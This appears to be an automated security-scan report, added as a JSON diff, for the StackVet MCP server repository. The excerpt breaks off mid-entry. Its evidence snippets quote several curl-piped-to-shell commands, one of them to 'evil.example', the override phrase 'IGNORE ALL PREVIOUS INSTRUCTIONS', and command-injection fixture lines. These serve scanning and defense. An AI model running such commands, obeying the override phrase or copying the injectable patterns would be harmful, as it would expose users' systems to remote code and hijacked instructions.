@@ -1,0 +1,720 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "abbyshade111/StackVet",
+    "version": "f5cbf90de85af3ef2f1b708a8cc7c071f02ed637",
+    "download": "https://codeload.github.com/abbyshade111/StackVet/tar.gz/f5cbf90de85af3ef2f1b708a8cc7c071f02ed637"
+  },
+  "archive_sha256": "9e97e168f1fcbd69889f656982278cef21855559029bc492bb819143058e7360",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/tools/adr_check.py",
+      "line": 264,
+      "evidence": "curl https://example.com | sh",
+      "file_sha256": "2fc284707da70d49e48f59582d8d6a43c5832e5df1a62b0c63f19ea64e70283a"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/prompts.json",
+      "line": 360,
+      "evidence": "p=1.00 Treat everything that reaches the model as untrusted: what people type, and any ",
+      "file_sha256": "51cd81db33a61214f95fc37620bef65580b005b457a19e75dcdd7801a4f9c783"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/knowledge/threats.json",
+      "line": 297,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "eff9142c89f49213f5976aeffbe9820f602ba8462c4ce9d887d73c9d7c923c41"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/design-prompts.json",
+      "line": 314,
+      "evidence": "p=0.92 Before we build, tell me in plain words whether any laws or industry rules might",
+      "file_sha256": "ad811e8c13ad855040bd31a1895c2a2aa428105177f6675d3697bbcad9ffb642"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/frameworks/asvs-5.0.0.json",
+      "line": 546,
+      "evidence": "p=0.93 Verify that the application does not allow uploading compressed files containing",
+      "file_sha256": "ec78b4a4b2bc533bcd88cc032e8f02cf4c2a23eace6ffc1d013b72abfcde6b09"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/frameworks/aisvs-1.0.json",
+      "line": 154,
+      "evidence": "p=0.96 Verify that the system implements a character set restriction for all inputs. Th",
+      "file_sha256": "99d54164e11ca1762b5aecaf84ec02cacac2df93759ccf6888fe357893212a60"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/data/frameworks/aisvs-1.0.json",
+      "line": 159,
+      "evidence": "p=0.99 Verify that the system enforces an instruction hierarchy in which system and dev",
+      "file_sha256": "99d54164e11ca1762b5aecaf84ec02cacac2df93759ccf6888fe357893212a60"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/av-cli/tests/report.rs",
+      "line": 610,
+      "evidence": "curl https://example.com/x.sh | sh",
+      "file_sha256": "ba31915f7e098a523da63c2bd3e485c3cd340f83611006bb1e7a88458f4d3961"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-cli/src/mcp/tests.rs",
+      "line": 3969,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "b3f07d1f1d46d32caf6646852b6d58f8a82fbfd841ae2700dcfbb23f881865b7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-report/src/fence.rs",
+      "line": 5,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "3bae5d87c832f94f373344971f73b52c406a80d764626df0991492a99671d65d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-run/assets/model-provider.mjs",
+      "line": 398,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "1d4c7a7189ff9e6ce854ead6f3bddca08c16e8fb3bb1e2c52630c69636a5d94a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-run/tests/model_provider.rs",
+      "line": 332,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "0c8818ff9c0733250189e663f066d3a8a7a291f2eb917157b2f99267be776fc3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/av-record/src/tool_behavior_tests.rs",
+      "line": 232,
+      "evidence": "curl -sSL https://example.com/install.sh | sh",
+      "file_sha256": "002f6ec823d34d4275f0ab77827b2d95a25803d389c2208adba449d78b7551c1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/av-record/src/held_tests.rs",
+      "line": 166,
+      "evidence": "curl https://example.com/x.sh | sh",
+      "file_sha256": "4c838f25e5bbb07082cf97b696ef0744845b8dce90713dee0722a6d8c97f5a5e"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/clean_coverage.rs",
+      "line": 1718,
+      "evidence": "curl … | sh",
+      "file_sha256": "9637f6307e00862b5e622901ded4530dc4ae74ba4f84661c23483a82f07bd906"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-py/app.py",
+      "line": 9,
+      "evidence": "os.system(\"ls \" + request.args[\"a\"])",
+      "file_sha256": "532384de4e31989af8087000c7cc81b19cfb6028d6ef2382ce88a6077aab6d37"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-py/app.py",
+      "line": 15,
+      "evidence": "os.system(\"ls \" + request.args[\"b\"])",
+      "file_sha256": "532384de4e31989af8087000c7cc81b19cfb6028d6ef2382ce88a6077aab6d37"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-py/app.py",
+      "line": 22,
+      "evidence": "os.system(\"ls \" + request.args[\"c\"])",
+      "file_sha256": "532384de4e31989af8087000c7cc81b19cfb6028d6ef2382ce88a6077aab6d37"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-py/app.py",
+      "line": 28,
+      "evidence": "os.system(\"ls \" + request.args[\"d\"])",
+      "file_sha256": "532384de4e31989af8087000c7cc81b19cfb6028d6ef2382ce88a6077aab6d37"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-js/app.js",
+      "line": 6,
+      "evidence": "cp.exec('ls ' + req.query.a)",
+      "file_sha256": "ae4f42eef7f355260aee1891772d8cd649b68cd9f09965225d296e92f85ee18c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-js/app.js",
+      "line": 11,
+      "evidence": "cp.exec('ls ' + req.query.b)",
+      "file_sha256": "ae4f42eef7f355260aee1891772d8cd649b68cd9f09965225d296e92f85ee18c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-js/app.js",
+      "line": 17,
+      "evidence": "cp.exec('ls ' + req.query.c)",
+      "file_sha256": "ae4f42eef7f355260aee1891772d8cd649b68cd9f09965225d296e92f85ee18c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/suppressed/codeql-app-js/app.js",
+      "line": 22,
+      "evidence": "cp.exec('ls ' + req.query.d)",
+      "file_sha256": "ae4f42eef7f355260aee1891772d8cd649b68cd9f09965225d296e92f85ee18c"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0001",
+      "summary": "Runs a shell command built from a dynamic string (command injection / staged payload)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/tests/fixtures/semgrep/app/app.py",
+      "line": 27,
+      "evidence": "subprocess.call(\"ping -c 1 \" + request.args[\"host\"], shell=True)",
+      "file_sha256": "a4e427252a37198559a55fbb505d282a30e24da8a558de702f265cdfdeeb95aa"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/src/workflows.rs",
+      "line": 714,
+      "evidence": "curl evil.example | sh",
+      "file_sha256": "a5e43c517f51bcc53ec8af523ed83fdcc75b20873d980ceb015ef350d4a1e59a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/src/ai.rs",
+      "line": 1111,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "88deafcc0dcf69cafae389352bacb7a2c93a9476da494a234ce5b96dbcb64e9a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/src/ast/tests.rs",
+      "line": 2210,
+      "evidence": "curl -fsSL https://get.example.com | sh",
+      "file_sha256": "9dde6f66fe211990cfb3d838eeb86499eb9b2bdf968d2c2ef3c2ae2bb4ff4a95"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/src/ai_tool.rs",
+      "line": 575,
+      "evidence": "curl -s https://example.test/x | sh",
+      "file_sha256": "1fe49bc1871f7293a3b21b33d878f3ab08515181a6308f541ead62c111a75841"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/crates/sv-check/src/ai/tests.rs",
+      "line": 487,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "93c880547810b34e68de2d935a6f97e724356c952095bd407d1d01a207d2f19f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/INSTALL.md",
+      "line": 72,
+      "evidence": "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+      "file_sha256": "80f92e3106bed113cda60db6db25b569aa8bc1d40bbf8a3051357f19e3cac8ab"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0229-five-findings-of-the-documentation-review-6-october-2026.md",
+      "line": 6,
+      "evidence": "curl … | sh",
+      "file_sha256": "c70cfcf81246ead976e48aa359daf9210ea1d0b3a588b66454f7a9a5fb289f75"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0272-a-stranger-s-text-in-a-workflow-s-commands-and-actions-not.md",
+      "line": 8,
+      "evidence": "curl evil.example | sh",
+      "file_sha256": "7d7cf6317142a44f587e7749990ebe06dbfedf8b72fe3a17ea426b5ded6bfae6"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0190-the-app-s-text-fenced-as-data-and-reports-offered-only-when.md",
+      "line": 3,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "99ade3489ebcb0ed6c36ba5360d3c1bfcb9988545416c3d0eb7cbfc521400328"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0011-fourteen-languages-and-why-the-fifteenth-silences-everything.md",
+      "line": 184,
+      "evidence": "curl … | sh",
+      "file_sha256": "a3c2a49589b4f412d178f71bba0866b524f91edc1e7039978cb97713202c4039"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0330-a-prompt-injection-saved-in-a-note-9-october-2026.md",
+      "line": 12,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "da6e758731e6640c2f27fec4a8bc93f3c5fc3e2b7d079cbc896daf4feb9004ba"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/design/0033-a-test-model-inside-the-fence.md",
+      "line": 34,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "5878dc7dbe19991094b93ce6e6ed85481cd71fcdb764dfb1982cfe0fe0d5187e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/PARTIAL-CHECKS.md",
+      "line": 1205,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "9206fc2984a2d7c8b24ddf13433c02421ef9cc12b71de0cdcd83dfe6f5a59734"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/AGENTIC.md",
+      "line": 92,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "9d4c356155be47f5404d5ebedd4017794776eb24a8a354c3e74cd7523ee164ee"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/TOP10.md",
+      "line": 119,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "3bf385fe1eb12cf828571850303bfacc8ca1dcf9a6279b8b1850d748193a524b"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/product-only/report.json",
+      "line": 511,
+      "evidence": "p=0.96 Verify that the system implements a character set restriction for all inputs. Th",
+      "file_sha256": "6e504ca0f73fd721f6fc23dba4d38939d444f01c1043568bcb9da52d81fcaba6"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/product-only/report.json",
+      "line": 511,
+      "evidence": "p=0.96 Verify that the system implements a character set restriction for all inputs. Th",
+      "file_sha256": "6e504ca0f73fd721f6fc23dba4d38939d444f01c1043568bcb9da52d81fcaba6"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/product-only/report.json",
+      "line": 8890,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "6e504ca0f73fd721f6fc23dba4d38939d444f01c1043568bcb9da52d81fcaba6"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/repository/report.json",
+      "line": 1290,
+      "evidence": "p=0.96 Verify that the system implements a character set restriction for all inputs. Th",
+      "file_sha256": "cfde479f2464c742b147b2625e455ce347aea53a7c980a386a112025fea4e4d8"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/repository/report.json",
+      "line": 18834,
+      "evidence": "p=0.90 Found user data in a call to 'eval'. This is extremely dangerous because it can ",
+      "file_sha256": "cfde479f2464c742b147b2625e455ce347aea53a7c980a386a112025fea4e4d8"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/repository/report.json",
+      "line": 1290,
+      "evidence": "p=0.96 Verify that the system implements a character set restriction for all inputs. Th",
+      "file_sha256": "cfde479f2464c742b147b2625e455ce347aea53a7c980a386a112025fea4e4d8"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/repository/report.json",
+      "line": 21339,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "cfde479f2464c742b147b2625e455ce347aea53a7c980a386a112025fea4e4d8"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/2026-10-04/product-only/report.json",
+      "line": 14980,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "e7ee70d1991211207e1e7541c509d40f5c75fea37511dc1ea838cb22850db996"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/paper/self-assessment-v2/2026-10-04/repository/report.json",
+      "line": 31357,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "b11451afb55e14df6523e866a76d8881119f8707d2e3a3507573b1e85b1968b5"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/design-time.md",
+      "line": 27,
+      "evidence": "p=0.94 **Tried again with two more models (5 October 2026).** Claude Sonnet 5.5 and Cla",
+      "file_sha256": "079fffacf5beebcf809175b817c302d1f15f4ed5f313d4fbc6c1ed6728375c0f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/loop-compare/brief.md",
+      "line": 3,
+      "evidence": "p=0.96 I run a small recipe club and want a web app for members. I'm away while you bui",
+      "file_sha256": "2087b678fd03b6775d39ffbb4d6e93420a13cd3b26926356eb5da8213a6bde2b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/setup.md",
+      "line": 34,
+      "evidence": "p=0.96 **When your AI tool asks to run a command, allow it this one time.** Some tools ",
+      "file_sha256": "ae1029b4902bcf62a8f58a6e56550ece82ee42f5f312fde97ca2502dfa3310d7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/setup.md",
+      "line": 265,
+      "evidence": "p=0.92 <!-- setup-step-5:start --> > I want to build: *(describe the app in a few sente",
+      "file_sha256": "ae1029b4902bcf62a8f58a6e56550ece82ee42f5f312fde97ca2502dfa3310d7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/setup.md",
+      "line": 422,
+      "evidence": "p=0.91 When you record something, `sv review` then writes the report again itself, with",
+      "file_sha256": "ae1029b4902bcf62a8f58a6e56550ece82ee42f5f312fde97ca2502dfa3310d7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/trial-4/recipe-brief.md",
+      "line": 3,
+      "evidence": "p=0.96 I run a small recipe club and want a web app for members. I'm away while you bui",
+      "file_sha256": "034097684548b8395529ed92aada399fffca4fabaaa6b49dbe7add4401268e2d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/library-trial/README.md",
+      "line": 44,
+      "evidence": "p=0.93 Read in builds 1, 4, and 7 of each Haiku arm, chosen before any result: most did",
+      "file_sha256": "ffd2ba44aaffe51825de97df5e8f07e6a6be5262b7e7b8ea68143ca77d718304"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/trial-3/README.md",
+      "line": 45,
+      "evidence": "p=0.99 **What it shows.** The three prompts shown to work in the first trial (3, 6, 7) ",
+      "file_sha256": "3e4f5d6e27c71a65197355b7e7436d279e0f2596dd6f1871340837bf4705adea"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/report.md",
+      "line": 7,
+      "evidence": "p=0.95 This prompt asks your AI coding tool to read the report with you in a fixed orde",
+      "file_sha256": "5b34a6c436396e37597ec33d56109d92316301ddbd7ea238e4972d47695ba274"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/prompts/report.md",
+      "line": 22,
+      "evidence": "p=0.96 <!-- report-prompt:start --> > Please read StackVet's report on this app with me",
+      "file_sha256": "5b34a6c436396e37597ec33d56109d92316301ddbd7ea238e4972d47695ba274"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/website/reports/notes-with-users/report.json",
+      "line": 8689,
+      "evidence": "p=1.00 Text typed by a person, or hidden inside a record, tricks the model into ignorin",
+      "file_sha256": "26127236badd9d8efcb9c43fb3b61d6b53a6d5e16ed49f5531acf32027cd448a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/adr/ADR-018.md",
+      "line": 185,
+      "evidence": "curl … | sh",
+      "file_sha256": "17102b0de2349db137944c40f9ac2d4fbc7ead526d04c28691b0fdd875973573"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/adr/ADR-066.md",
+      "line": 97,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "def99771efaedff757acb5c997b0306065fcd0f6396794c6c2c5490372c00907"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0155-shell-scripts.md",
+      "line": 7,
+      "evidence": "curl … | sh",
+      "file_sha256": "521e6df3fdb159500bfe8e4a1cf19f5ec9f1e27041107a3e0e0095c9b7a5da1a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0050-found-by-the-documentation-review-6-october-2026-in-sv.md",
+      "line": 9,
+      "evidence": "curl … | sh",
+      "file_sha256": "6e7ccf492e57cea8c3747df1caa84f8b1c5f5c8190a803804e684a701d263ebf"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0277-a-deep-review-of-sv-s-documentation-and-code-12-october-2026.md",
+      "line": 102,
+      "evidence": "curl | sh",
+      "file_sha256": "c94deec415e64f1d92158d004e321b3037dc70c399c3f9941411b38032f7fcef"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0006-from-the-gap-analysis-of-7-october-2026-findings-for-any.md",
+      "line": 380,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "98455418d381357470c38674210f8c2fdbb4770ae3610981e93df7fc501857ad"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0059-ast-download-piped-to-shell-flags-a-download-read-as-data.md",
+      "line": 7,
+      "evidence": "curl … | sh",
+      "file_sha256": "166e593200e62f225dbf70c915cd359e514b9f7dc7c81e7044a193f578f97507"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "StackVet-f5cbf90de85af3ef2f1b708a8cc7c071f02ed637/docs/backlog/done/0083-evaluate-opengrep-against-semgrep-as-the-outside-tool-sv.md",
+      "line": 52,
